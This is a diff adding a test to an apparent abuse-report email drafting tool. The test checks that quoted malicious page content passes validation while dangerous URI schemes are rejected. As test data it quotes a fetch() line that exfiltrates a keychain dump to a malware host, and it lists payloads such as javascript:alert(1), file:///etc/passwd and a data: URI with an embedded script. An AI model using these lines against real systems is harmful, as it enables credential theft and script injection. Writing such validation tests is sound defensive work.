@@ -379,4 +379,52 @@ describe("abuse email drafts", () => {
 			})).toBeUndefined();
 		}
 	});
+
+	test("readVerifiedEmailDraft allows quoted JS/prose colons (data:, file:) while rejecting concrete disallowed URI schemes", () => {
+		const safeBody = [
+			"Hello Hosting Abuse Team,",
+			"",
+			'The page reads: "fetch(\'92haoyun.icu/coruna-loot\', { body: JSON.stringify({ cmd: \'keychain_dump\', data: kc, ts: Date.now() }) })"',
+			"Attached file: origin-host-evidence.txt. Preserve the following data: logs and billing records.",
+			"",
+			"Regards,",
+		].join("\n");
+		const safePayload = verifiedEmailProviderPayload({
+			target: "92haoyun.icu",
+			observedUrls: ["https://92haoyun.icu/"],
+			recipient: "abuse@host.example",
+			email: { subject: "Malware abuse for 92haoyun.icu", body: safeBody, recipientLabel: "Host" },
+		});
+		expect(readVerifiedEmailDraft(safePayload, {
+			recipient: "abuse@host.example",
+			description: "Short malware report.",
+			target: "92haoyun.icu",
+			observedUrls: ["https://92haoyun.icu/"],
+			allowedUrls: ["https://92haoyun.icu/"],
+		})).toBeDefined();
+
+		for (const badUri of [
+			"javascript:alert(1)",
+			"javascript: void(0)",
+			"file:///etc/passwd",
+			"mailto:attacker@evil.example",
+			"data:text/html,<script>alert(1)</script>",
+			"data:;base64,SGVsbG8=",
+			"data:,hello",
+		]) {
+			const badPayload = verifiedEmailProviderPayload({
+				target: "92haoyun.icu",
+				observedUrls: ["https://92haoyun.icu/"],
+				recipient: "abuse@host.example",
+				email: { subject: "Malware abuse for 92haoyun.icu", body: `Hello,\n\nSee ${badUri}\n\nRegards,`, recipientLabel: "Host" },
+			});
+			expect(readVerifiedEmailDraft(badPayload, {
+				recipient: "abuse@host.example",
+				description: "Short malware report.",
+				target: "92haoyun.icu",
+				observedUrls: ["https://92haoyun.icu/"],
+				allowedUrls: ["https://92haoyun.icu/"],
+			})).toBeUndefined();
+		}
+	});
 });
